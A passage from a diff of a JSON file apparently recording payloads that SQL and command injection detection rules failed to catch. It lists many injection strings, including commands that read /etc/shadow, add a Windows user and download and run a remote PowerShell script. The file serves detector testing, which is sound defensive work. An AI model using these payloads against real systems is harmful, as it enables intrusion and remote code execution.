@@ -2,6 +2,450 @@
   "false_negatives": [
     {
       "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0055",
+      "technique": "plain",
+      "text": "/api/v1/search?q=or 1=1 or \"\"="
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0056",
+      "technique": "plain",
+      "text": "||UTL_HTTP.REQUEST"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0062",
+      "technique": "plain",
+      "text": "anything' OR 'x'='x"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0063",
+      "technique": "plain",
+      "text": "/api/v1/search?q=')%20or%20('x'='x"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0066",
+      "technique": "plain",
+      "text": "; execute immediate 'sel' || 'ect us' || 'er'"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0067",
+      "technique": "plain",
+      "text": "/api/v1/search?q=' (select top 1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0086",
+      "technique": "plain",
+      "text": "'OR '' = '\tAllows authentication without a valid username."
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0094",
+      "technique": "plain",
+      "text": "' || myappadmin.adduser('admin', 'newpass') || '"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0100",
+      "technique": "plain",
+      "text": "'||utl_http.request('httP://192.168.1.1/')||'"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0111",
+      "technique": "plain",
+      "text": "/api/v1/search?q=\" or \"x\"=\"x"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0120",
+      "technique": "plain",
+      "text": "admin\" or \"1\"=\"1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0122",
+      "technique": "plain",
+      "text": "' or ''&'"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0126",
+      "technique": "plain",
+      "text": "\" or \"\"*\""
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0133",
+      "technique": "plain",
+      "text": "/api/v1/search?q=root\" or \"1\"=\"1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0134",
+      "technique": "plain",
+      "text": "\" or 1=1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0135",
+      "technique": "plain",
+      "text": "/api/v1/search?q=root\" or 1=1 or \"\"=\""
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0140",
+      "technique": "plain",
+      "text": "root') or '1'='1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0145",
+      "technique": "plain",
+      "text": "/api/v1/search?q=admin\"or 1=1 or \"\"=\""
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0269",
+      "technique": "plain",
+      "text": "/api/v1/search?q=\" or \"\"&\""
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0271",
+      "technique": "plain",
+      "text": "/api/v1/search?q=admin') or ('1'='1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0274",
+      "technique": "plain",
+      "text": "admin') or '1'='1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0288",
+      "technique": "evasion",
+      "text": "or 1=1\u2013"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0291",
+      "technique": "plain",
+      "text": "/api/v1/search?q=' or 'one'='one"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0292",
+      "technique": "plain",
+      "text": "\" or \"\"=\""
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0298",
+      "technique": "plain",
+      "text": "AND 7300=7300 AND ('pKlZ'='pKlZ"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0301",
+      "technique": "plain",
+      "text": "/api/v1/search?q=AS INJECTX WHERE 1=1 AND 1=1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0303",
+      "technique": "plain",
+      "text": "/api/v1/search?q=and (select substring(@@version,3,1))='S'"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0304",
+      "technique": "plain",
+      "text": "AND 7300=7300 AND 'pKlZ'='pKlZ"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0429",
+      "technique": "plain",
+      "text": "+IN+%28815914%2C+815913%29%0A"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0432",
+      "technique": "plain",
+      "text": "/get?a=A%3C%3Ea&b=s%3C%3Es"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0434",
+      "technique": "plain",
+      "text": "db_name("
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0435",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"pg_catalog\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0436",
+      "technique": "plain",
+      "text": "email=admin%40juice-sh.op%5C'%20or%20json_valid%20(id);"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0438",
+      "technique": "plain",
+      "text": "CURRENT_USER("
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0441",
+      "technique": "plain",
+      "text": "/get?sql_table=sELecT%20slEep%20%285%20%5E%202%29"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0445",
+      "technique": "plain",
+      "text": "/get?var=%27%3b%23"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0448",
+      "technique": "plain",
+      "text": ",varname%22=somedata"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0449",
+      "technique": "plain",
+      "text": "VALUES ('192.168.0.1', 'test')"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0451",
+      "technique": "plain",
+      "text": "pay%3DOR+%287319%3D8742%29"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0452",
+      "technique": "plain",
+      "text": "/get?i=2.2250738585072011e-308"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0453",
+      "technique": "plain",
+      "text": "{ \"2.2250738585072011e-308\":\"foo\" }"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0454",
+      "technique": "plain",
+      "text": "/get?var=%29like%28"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0455",
+      "technique": "plain",
+      "text": "/get?var=%29%20like%20%28"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0459",
+      "technique": "plain",
+      "text": "/get?var=EXECUTE%20IMMEDIATE%20%22"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0464",
+      "technique": "plain",
+      "text": "/get?test=Xunionselectfrom"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0465",
+      "technique": "plain",
+      "text": "/get?var=union%20select%20col%20from"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0467",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"select pg_sleep\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0470",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\") when 234 then\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0471",
+      "technique": "plain",
+      "text": "var=) when 234 then&foo=bar"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0473",
+      "technique": "plain",
+      "text": "/get?var=order%20by%20if(1%3D1%2C1%2Csleep(1))"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0478",
+      "technique": "plain",
+      "text": "email='||true"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0484",
+      "technique": "plain",
+      "text": "{ \"' union/\":\"foo\" }"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0486",
+      "technique": "plain",
+      "text": ") AS `carrier_id` from"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0487",
+      "technique": "plain",
+      "text": "var=++as+bar+from+t"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0492",
+      "technique": "plain",
+      "text": "/page?filter=xor%205-"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0495",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"and '5'orig_var_datavarname\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0497",
+      "technique": "plain",
+      "text": "pay=user%28"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0499",
+      "technique": "plain",
+      "text": "var=%21%40%23%24%25%5e%26%2a%28%29%2d%3d"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0502",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\";;dd foo bar\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0503",
+      "technique": "plain",
+      "text": "id=%E2%80%98%20%2d"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0506",
+      "technique": "plain",
+      "text": "var=mod%281%2C1%29;SET%20%40a%3Db%270111001101100101011011000110010101100011011101000010000001110011011011000110010101100101011100000010100000110001001100000010100100111011%27%3Bprepare%20b%20from%20%40a%3Bexecute%20b%3B"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0508",
+      "technique": "plain",
+      "text": "var=foo...."
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0510",
+      "technique": "plain",
+      "text": "pay=sp_executesql"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0513",
+      "technique": "evasion",
+      "text": "\":\"[0,\\x22"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0514",
+      "technique": "plain",
+      "text": "pay='0:0:6"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0518",
+      "technique": "plain",
+      "text": "/get?`bla`"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0520",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"'bla'\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0524",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"a'or'a\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0525",
+      "technique": "plain",
+      "text": "var=foo%5c''or'oof"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0528",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"admin@juice-sh.op';\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0530",
+      "technique": "plain",
+      "text": "email=admin%40juice-sh.op`;"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0532",
+      "technique": "plain",
+      "text": "id=OR%20%27%7B%22b%22%3A2%7D%27%3A%3Ajsonb%20%3C%20%27%7B%22a%22%3A1%2C%20%22b%22%3A2%7D%27%3A%3Ajsonb"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0533",
+      "technique": "plain",
+      "text": "foo=1.e(ascii)"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0536",
+      "technique": "plain",
+      "text": "/get?var=%20exec%20xp_cmdshell"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
       "id": "S0004",
       "technique": "plain",
       "text": "/api/v1/search?q=' OR ''='"
@@ -14,15 +458,15 @@
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
-      "id": "S0024",
+      "id": "S0023",
       "technique": "plain",
-      "text": "/api/v1/search?q=\" OR \"1\"=\"1"
+      "text": "' OR 'a'='a"
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
-      "id": "S0032",
+      "id": "S0024",
       "technique": "plain",
-      "text": "/api/v1/search?q=') OR ('1'='1"
+      "text": "/api/v1/search?q=\" OR \"1\"=\"1"
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
@@ -32,21 +476,21 @@
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
-      "id": "S0037",
-      "technique": "evasion",
-      "text": "%2527%2520OR%25201%253D1"
+      "id": "S0034",
+      "technique": "plain",
+      "text": "/api/v1/search?q=' or 'x'='x"
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
-      "id": "S0038",
+      "id": "S0036",
       "technique": "evasion",
-      "text": "/api/v1/search?q=1 UNION%0ASELECT 1,2,3"
+      "text": "/api/v1/search?q=%27%20OR%20%271%27%3D%271"
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
-      "id": "S0040",
+      "id": "S0039",
       "technique": "evasion",
-      "text": "/api/v1/search?q=' || '1'='1"
+      "text": "%55NION %53ELECT 1,2"
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
@@ -62,27 +506,651 @@
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
-      "id": "S0023",
+      "id": "P0052",
       "technique": "plain",
-      "text": "' OR 'a'='a"
+      "text": "hi') or ('a'='a"
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
-      "id": "S0034",
+      "id": "P0065",
       "technique": "plain",
-      "text": "/api/v1/search?q=' or 'x'='x"
+      "text": "/api/v1/search?q=0x770061006900740066006F0072002000640065006C00 ..."
     },
     {
       "rule": "SQL_INJECTION_INDICATOR",
-      "id": "S0036",
+      "id": "P0069",
+      "technique": "plain",
+      "text": "/api/v1/search?q=or '7659'='7659"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0097",
       "technique": "evasion",
-      "text": "/api/v1/search?q=%27%20OR%20%271%27%3D%271"
+      "text": "/api/v1/search?q=\u2019 or \u20181\u2019=\u20191"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0118",
+      "technique": "plain",
+      "text": "admin\") or \"1\"=\"1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0293",
+      "technique": "plain",
+      "text": "/api/v1/search?q=AND 1083=1083 AND (1427=1427"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0310",
+      "technique": "plain",
+      "text": "and (select substring(@@version,1,1))='M'"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0313",
+      "technique": "plain",
+      "text": "/api/v1/search?q=OR 2947=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(500000000/2))))"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0428",
+      "technique": "plain",
+      "text": "%21%3D"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0431",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"1=1\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0440",
+      "technique": "plain",
+      "text": "/get?sql_table=sELecT%20slEep%20%2810.2%29"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0442",
+      "technique": "plain",
+      "text": "/get?var=%3B%20sleep%280%29"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0450",
+      "technique": "plain",
+      "text": "pay%3D%26%26%28null%3D%3D%28"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0456",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"%22+WAITFOR+DELAY+%27%0A\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0457",
+      "technique": "plain",
+      "text": "%27%3B+waitfor+delay+%27%0A"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0460",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\" HAVING COUNT(CustomerID) &gt; 5\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0461",
+      "technique": "plain",
+      "text": "/get?var=%20HAVING%20COUNT%28CustomerID%29%20%3E%205"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0468",
+      "technique": "plain",
+      "text": "{\"$where\": \"foo\"}"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0474",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"procedure analyse (\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0475",
+      "technique": "plain",
+      "text": "/get/index.php?id=div(23,-2)"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0477",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"&quot;'\"></a></root>"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0493",
+      "technique": "plain",
+      "text": "/api?id=xor%2099%3E"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0515",
+      "technique": "plain",
+      "text": "/get?test=9999+or+%2F*%2Boptimizer+hint+*%2F+true"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0519",
+      "technique": "plain",
+      "text": "/get?'bla'"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0523",
+      "technique": "plain",
+      "text": "var=foo'or'oof"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0527",
+      "technique": "plain",
+      "text": "email=admin@juice-sh.op';&password=foo"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "P0529",
+      "technique": "plain",
+      "text": "email=root%40example.com%27%2F%2A%20comment%20%2A%2F%3B"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "S0032",
+      "technique": "plain",
+      "text": "/api/v1/search?q=') OR ('1'='1"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "S0038",
+      "technique": "evasion",
+      "text": "/api/v1/search?q=1 UNION%0ASELECT 1,2,3"
+    },
+    {
+      "rule": "SQL_INJECTION_INDICATOR",
+      "id": "S0040",
+      "technique": "evasion",
+      "text": "/api/v1/search?q=' || '1'='1"
     },
     {
       "rule": "COMMAND_INJECTION_EXPLOIT",
-      "id": "S0080",
+      "id": "P0004",
+      "technique": "plain",
+      "text": "%26%26echo$IFSVHKGMR$((26%2B28))$(echo$IFSVHKGMR)VHKGMR\""
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0005",
+      "technique": "plain",
+      "text": "/api/v1/search?q=\"%7Cecho$IFSAZYLZZ$((51%2B97))$(echo$IFSAZYLZZ)AZYLZZ%27"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0008",
       "technique": "evasion",
-      "text": "/api/v1/search?q=%3B%20cat%20/etc/passwd"
+      "text": "')print(`echo%20VEMMAU;echo%20$((59%2B39));echo%20VEMMAU;echo%20VEMMAU`)%3B%2529%257DVEMMAU"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0009",
+      "technique": "plain",
+      "text": "/api/v1/search?q=%26echo$IFSOXDOPZ$((45%2B42))$(echo$IFSOXDOPZ)OXDOPZ&"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0010",
+      "technique": "plain",
+      "text": "&&echo$IFSPKZNVA$((74%2B55))$(echo$IFSPKZNVA)PKZNVA%27"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0012",
+      "technique": "plain",
+      "text": "\"&echo%20EHEGZM$((64%2B33))$(echo%20EHEGZM)EHEGZM%7C"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0013",
+      "technique": "plain",
+      "text": "/api/v1/search?q=%27%26echo$IFSDXNLEZ$((56%2B76))$(echo$IFSDXNLEZ)DXNLEZ%2F%2F"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0014",
+      "technique": "plain",
+      "text": "%22%26echo$IFSPAQLDV$((40%2B74))$(echo$IFSPAQLDV)PAQLDV&"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0015",
+      "technique": "plain",
+      "text": "/api/v1/search?q=\"%3Becho%20XKMIXJ$((55%2B55))$(echo%20XKMIXJ)XKMIXJ"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0018",
+      "technique": "plain",
+      "text": "%22%26echo$IFSVNUDZG$((59%2B14))$(echo$IFSVNUDZG)VNUDZG//"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0019",
+      "technique": "plain",
+      "text": "/api/v1/search?q=%3Becho$IFSGCRBKK$((37%2B88))$(echo$IFSGCRBKK)GCRBKK\\"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0020",
+      "technique": "plain",
+      "text": "%22;echo$IFSHREURS$((4%2B58))$(echo$IFSHREURS)HREURS%26"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0021",
+      "technique": "evasion",
+      "text": "/api/v1/search?q=')print(`echo%20WUCPEY%0aecho%20$((63%2B16))%0aecho%20WUCPEY%0aecho%20WUCPEY`)%3B%252523WUCPEY"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0024",
+      "technique": "plain",
+      "text": "%27&&echo%20EFAUWG$((53%2B25))$(echo%20EFAUWG)EFAUWG%7C"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0028",
+      "technique": "plain",
+      "text": "${shell_exec(print(`echo%20FDGAHQ`.`echo%20$((87%2B87))`.`echo%20FDGAHQ`.`echo%20FDGAHQ`)%3BFDGAHQ"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0029",
+      "technique": "evasion",
+      "text": "/api/v1/search?q=')print(`echo%20VHLBFA\\necho%20$((78%2B60))\\necho%20VHLBFA\\necho%20VHLBFA`)%3B%25252529%2525257DVHLBFA"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0031",
+      "technique": "plain",
+      "text": "/api/v1/search?q=${popen(print(`echo%20VGNVLG`.`echo%20$((76%2B39))`.`echo%20VGNVLG`.`echo%20VGNVLG`)%3BVGNVLG"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0033",
+      "technique": "plain",
+      "text": "/api/v1/search?q=&&echo$IFSNOYZQL$((99%2B8))$(echo$IFSNOYZQL)NOYZQL"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0035",
+      "technique": "plain",
+      "text": "/api/v1/search?q=&echo$IFSHURAOO$((4%2B19))$(echo$IFSHURAOO)HURAOO%27"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0036",
+      "technique": "evasion",
+      "text": ")print(`echo%20YKQUFP\\necho%20$((94%2B91))\\necho%20YKQUFP\\necho%20YKQUFP`)%3B.%25252522YKQUFP"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0037",
+      "technique": "plain",
+      "text": "/api/v1/search?q='echo$IFSMHUBAH$((13%2B52))$(echo$IFSMHUBAH)MHUBAH//"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0039",
+      "technique": "plain",
+      "text": "/api/v1/search?q=%26echo$IFSEHCFWA$((81%2B0))$(echo$IFSEHCFWA)EHCFWA%27"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0040",
+      "technique": "plain",
+      "text": "'||echo$IFSVWMBCL$((58%2B34))$(echo$IFSVWMBCL)VWMBCL\\"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0207",
+      "technique": "plain",
+      "text": "/api/v1/search?q=;/usr/bin/id\\n"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0208",
+      "technique": "plain",
+      "text": "%22%0A/usr/bin/id%0A%22"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0209",
+      "technique": "plain",
+      "text": "/api/v1/search?q=a);/usr/bin/id|"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0211",
+      "technique": "plain",
+      "text": "/api/v1/search?q=;system('id')"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0213",
+      "technique": "plain",
+      "text": "/api/v1/search?q=&lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/shadow&quot;--&gt;"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0215",
+      "technique": "plain",
+      "text": "/api/v1/search?q=%0A/usr/bin/id%0A"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0219",
+      "technique": "plain",
+      "text": "/api/v1/search?q='||/usr/bin/id|'"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0220",
+      "technique": "plain",
+      "text": "|/usr/bin/id"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0222",
+      "technique": "plain",
+      "text": "&lt;!--#exec%20cmd=&quot;/bin/cat%20/etc/passwd&quot;--&gt;"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0223",
+      "technique": "plain",
+      "text": "/api/v1/search?q=a;/usr/bin/id"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0225",
+      "technique": "plain",
+      "text": "/api/v1/search?q=%0a id %0a"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0228",
+      "technique": "plain",
+      "text": "&& system('curl https://crowdshield.com/.testing/rce_vuln.txt');"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0229",
+      "technique": "plain",
+      "text": "/api/v1/search?q=; net user hacker Password1 /ADD"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0231",
+      "technique": "plain",
+      "text": "/api/v1/search?q=&& dir C:\\Users"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0232",
+      "technique": "plain",
+      "text": "&&type C:\\\\boot.ini"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0237",
+      "technique": "plain",
+      "text": "/api/v1/search?q=&& netstat -an"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0238",
+      "technique": "plain",
+      "text": "&& pwd"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0241",
+      "technique": "plain",
+      "text": "/api/v1/search?q=%2 -n 21 127.0.0.1||`ping -c 21 127.0.0.1` #' |ping -n 21 127.0.0.1||`ping -c 21 127.0.0.1` #\\\" |ping -n 21 127.0.0.1"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0244",
+      "technique": "plain",
+      "text": "&& dir"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0363",
+      "technique": "plain",
+      "text": "cmd=;iex (iwr http://10.0.10.10:8000/x.ps1)"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0366",
+      "technique": "plain",
+      "text": "/get?foo=%26+FOR+%25%25a+IN+%28a%2Cb%2Cc%29+DO+cmd"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0367",
+      "technique": "plain",
+      "text": "/get?foo=%26+FOR+%2FF+%22tokens%3D1-3%22+%25A+IN+%28%22jejeje+brbr%22%29+DO+%40echo+pwnd"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0368",
+      "technique": "plain",
+      "text": "{ \"() { :; }\":\"foo\" }"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0369",
+      "technique": "plain",
+      "text": "rce=alias double=\"curl\"&quote google.com"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0370",
+      "technique": "plain",
+      "text": "rce=alias \"quote\"=curl&quote google.com"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0372",
+      "technique": "plain",
